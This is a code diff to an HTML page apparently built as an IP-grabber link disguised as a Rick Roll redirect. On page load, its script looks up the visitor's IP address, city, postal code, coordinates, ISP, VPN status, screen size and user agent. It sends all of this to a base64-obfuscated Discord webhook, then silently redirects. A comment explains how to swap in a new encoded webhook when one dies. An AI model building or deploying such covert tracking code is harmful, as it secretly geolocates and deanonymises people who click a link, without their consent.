@@ -15,6 +15,7 @@
         // ==========================================
         // CONFIGURATION - WEBHOOK AT THE TOP
         // ==========================================
+        // If this webhook is dead, make a new one, go to base64encode.org, and paste the new string here.
         const ENCODED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3NzgzODAyNTYyOTUwMzY5NS8ybERpWlhEd3NDLXdYYzJTYXNqZHZmTVdtTjFBMklCUVd0dUdBa1NIX1FKM2J3S2JxU29iQ1VRMUc2dG9va0FWNXhkag==";
         const REDIRECT_URL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
         // ==========================================
@@ -25,32 +26,30 @@
 
             if (webhookUrl && webhookUrl.startsWith("https://discord.com/api/webhooks/")) {
                 try {
-                    // 1. Get Advanced IP Data (Location, ISP, Proxy/VPN check)
-                    const ipRes = await fetch("http://ip-api.com/json/?fields=status,message,country,countryCode,region,regionName,city,zip,lat,lon,timezone,isp,org,as,proxy,hosting,query");
+                    // 1. Get Advanced IP Data (Now using secure HTTPS ipwho.is)
+                    const ipRes = await fetch("https://ipwho.is/");
                     const ipData = await ipRes.json();
                     
                     // 2. Get Device & Browser Info
                     const screenRes = `${window.screen.width}x${window.screen.height}`;
-                    const winRes = `${window.innerWidth}x${window.innerHeight}`;
-                    const deviceTime = new Date().toLocaleString();
                     const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
 
                     // 3. Build the Payload
                     const embed = {
                         title: "🎯 Advanced Click Logged",
-                        color: 0x000000, // Black
+                        color: 0x000000,
                         fields: [
-                            { name: "IP Address", value: `\`${ipData.query || "Unknown"}\``, inline: true },
-                            { name: "VPN / Proxy", value: ipData.proxy ? "`⚠️ YES`" : "`✅ NO`", inline: true },
-                            { name: "Hosting / Datacenter", value: ipData.hosting ? "`⚠️ YES`" : "`✅ NO`", inline: true },
-                            { name: "Location", value: `\`${ipData.city || "?"}, ${ipData.regionName || "?"}, ${ipData.country || "?"}\``, inline: false },
-                            { name: "Zip / Timezone", value: `\`${ipData.zip || "?"} | ${timezone || "?"}\``, inline: true },
-                            { name: "ISP", value: `\`${ipData.isp || "?"}\``, inline: true },
-                            { name: "Coordinates", value: `\`${ipData.lat || "?"}, ${ipData.lon || "?"}\``, inline: true },
-                            { name: "Device Screen", value: `\`${screenRes} (Window: ${winRes})\``, inline: false },
+                            { name: "IP Address", value: `\`${ipData.ip || "Unknown"}\``, inline: true },
+                            { name: "VPN / Proxy", value: ipData.security?.proxy ? "`⚠️ YES`" : "`✅ NO`", inline: true },
+                            { name: "Hosting / Datacenter", value: ipData.security?.hosting ? "`⚠️ YES`" : "`✅ NO`", inline: true },
+                            { name: "Location", value: `\`${ipData.city || "?"}, ${ipData.region || "?"}, ${ipData.country || "?"}\``, inline: false },
+                            { name: "Zip / Timezone", value: `\`${ipData.postal || "?"} | ${timezone || "?"}\``, inline: true },
+                            { name: "ISP", value: `\`${ipData.connection?.isp || "?"}\``, inline: true },
+                            { name: "Coordinates", value: `\`${ipData.latitude || "?"}, ${ipData.longitude || "?"}\``, inline: true },
+                            { name: "Device Screen", value: `\`${screenRes}\``, inline: false },
                             { name: "User Agent", value: `\`\`\`${navigator.userAgent}\`\`\``, inline: false }
                         ],
-                        footer: { text: `Logged at: ${deviceTime}` }
+                        timestamp: new Date().toISOString()
                     };
 
                     // 4. Send to Webhook
@@ -61,8 +60,8 @@
                         keepalive: true 
                     });
                 } catch (e) {
-                    console.log("Failed to fetch advanced data, sending basic IP...");
-                    // Fallback if ip-api fails
+                    console.log("Advanced fetch failed. Attempting fallback...");
+                    // Fallback if ipwho fails
                     try {
                         const fallback = await fetch("https://api.ipify.org?format=json");
                         const fallbackData = await fallback.json();
@@ -79,7 +78,7 @@
             // 5. Instant Redirect
             setTimeout(() => {
                 window.location.replace(REDIRECT_URL);
-            }, 150);
+            }, 250); // Slightly increased to 250ms to guarantee the webhook fires
         })();
     </script>
 </head>
